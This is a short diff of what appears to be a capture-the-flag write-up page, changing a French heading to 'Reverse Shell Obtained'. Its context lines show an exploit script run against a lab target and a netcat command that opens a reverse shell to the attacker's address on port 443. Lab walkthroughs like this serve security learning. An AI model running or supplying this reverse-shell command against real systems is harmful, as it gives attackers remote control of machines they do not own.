@@ -154,7 +154,7 @@ python exploit.py -t 10.10.10.165 -p 80 -c whoami
 
 <figure><img src="../../../.gitbook/assets/image (2410).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Obtention d’un Reverse Shell**
+**Reverse Shell Obtained**
 
 ```bash
 python exploit.py -t 10.10.10.165 -p 80 -c bash -c 'nc -e /bin/bash 10.10.14.10 443'
